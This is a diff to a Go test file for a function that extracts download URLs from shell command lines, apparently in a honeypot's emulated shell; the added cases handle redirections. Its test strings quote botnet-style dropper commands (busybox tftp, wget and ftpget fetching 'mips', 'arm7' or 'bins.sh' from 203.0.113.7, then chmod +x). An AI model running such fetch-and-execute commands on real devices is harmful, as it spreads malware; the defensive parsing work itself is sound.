@@ -146,6 +146,16 @@ func TestDownloadURL(t *testing.T) {
 		{"ftpget 203.0.113.7 x.sh", "ftp://203.0.113.7/x.sh"},
 		{"ftpget 203.0.113.7", ""},
 		{"echo wget; uname -a", ""},
+		// redirections are not arguments (found in the data: "wget --help 2>&1" gave "http://2>")
+		{"wget --help 2>&1 | head -3", ""},
+		{"/bin/busybox wget 2>/dev/null; /bin/busybox tftp 2>&1", ""},
+		{"wget -q 203.0.113.7/a 2>/dev/null", "http://203.0.113.7/a"},
+		{"wget > /dev/null 203.0.113.7/b", "http://203.0.113.7/b"},        // "> f": f is the target
+		{"wget 203.0.113.7/c>/tmp/o", "http://203.0.113.7/c"},             // the word before the operator stays
+		{"wget 12>/tmp/o 203.0.113.7/d", "http://203.0.113.7/d"},          // 12 = a descriptor
+		{"tftp -g -r x 203.0.113.7 2> /dev/null", "tftp://203.0.113.7/x"}, // not port "2>"
+		{"tftp -g -r x 203.0.113.7 69 >>/tmp/log </dev/null", "tftp://203.0.113.7:69/x"},
+		{"ftpget 203.0.113.7 a b 1>&2", "ftp://203.0.113.7/b"},
 	}
 	for _, tt := range tests {
 		if got := downloadURL(tt.line); got != tt.want {
@@ -167,7 +177,8 @@ func TestDownloadURLMatchesShell(t *testing.T) {
 		"cd /tmp || cd /var/run; busybox tftp -g -r mips 203.0.113.7; chmod +x mips",
 		"tftp -l bot -r bins/arm7 -g 203.0.113.7 6969", "tftp -g -l bot 203.0.113.7", "tftp -g -r /abs 203.0.113.7",
 		"ftpget -v -u anonymous -p anonymous -P 2121 203.0.113.7 bins.sh bins/arm7", "ftpget 203.0.113.7 x.sh",
-		"ftpget 203.0.113.7 /pub/x.sh",
+		"ftpget 203.0.113.7 /pub/x.sh", "wget -q 203.0.113.7/a 2>/dev/null", "wget > /dev/null 203.0.113.7/b",
+		"wget 203.0.113.7/c>/tmp/o", "tftp -g -r x 203.0.113.7 69 >>/tmp/log </dev/null", "ftpget 203.0.113.7 a b 1>&2",
 	} {
 		sh := vfs.NewShell()
 		sh.Run(line)
@@ -177,8 +188,8 @@ func TestDownloadURLMatchesShell(t *testing.T) {
 			same++
 		}
 	}
-	if same != 17 {
-		t.Errorf("%d lines gave a URL both ways, want all 17", same)
+	if same != 22 {
+		t.Errorf("%d lines gave a URL both ways, want all 22", same)
 	}
 }
 
